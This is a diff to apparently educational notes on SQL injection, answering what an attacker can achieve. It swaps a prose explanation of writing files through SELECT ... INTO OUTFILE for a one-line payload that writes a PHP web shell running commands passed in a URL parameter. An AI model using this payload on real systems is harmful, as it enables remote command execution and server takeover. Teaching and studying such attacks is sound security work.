@@ -122,8 +122,11 @@ This will delay the app for 10 seconds.
 
 *What can you do with a SQL injection? hint: what does attacker want to achieve as end-goal?**
 
-SQL database systems typically have an export mechanism which can write arbitrary files on the server, e. g. SELECT ... INTO OUTFILE in MySQL. If an attacker is able to assemble such a query and isn't stopped by restrictive permissions, they can in fact create PHP scripts. Now they still need to get the server to execute the script. In the easiest case, they have write access to a web directory. If they request the script, the webserver will happily execute it.
 
+```
+# uploading webshell
+SELECT "<?php exec($_GET['cmd']) ?>" INTO OUTFILE "/path/to/webshell.php"
+```
 * Steps
 
 1. Identify the vulnerability.
